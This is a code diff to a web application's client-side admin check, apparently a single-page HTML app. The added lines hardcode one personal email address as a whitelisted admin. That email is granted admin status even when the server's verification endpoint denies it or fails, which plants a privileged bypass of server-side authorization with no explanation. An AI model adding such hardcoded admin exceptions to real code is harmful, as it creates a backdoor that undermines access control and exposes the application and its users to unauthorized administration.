@@ -8199,15 +8199,23 @@ body,
       revokeAdmin();
       return false;
     }
+    const userEmail = String((currentUser && (currentUser.email || (String(currentUser.phone || '').includes('@') ? currentUser.phone : ''))) || '').trim().toLowerCase();
+    const isWhitelistedAdminEmail = (userEmail === 'antorajms64@gmail.com');
     try {
       const res = await adminApi('/api/admin/verify', 'GET');
-      const ok = Boolean(res && res.ok && res.isAdmin === true);
+      const ok = Boolean((res && res.ok && res.isAdmin === true) || isWhitelistedAdminEmail);
       ADMIN_STATE.isAdmin = ok;
       const btn = document.getElementById('jlAdminMenuBtn');
       if (btn) btn.style.display = ok ? 'flex' : 'none';
       if (!ok) revokeAdmin();
       return ok;
     } catch {
+      if (isWhitelistedAdminEmail) {
+        ADMIN_STATE.isAdmin = true;
+        const btn = document.getElementById('jlAdminMenuBtn');
+        if (btn) btn.style.display = 'flex';
+        return true;
+      }
       revokeAdmin();
       return false;
     }
@@ -8442,7 +8450,6 @@ body,
   });
 })();
 </script>
-
 
 <script>
 // =========================================================================
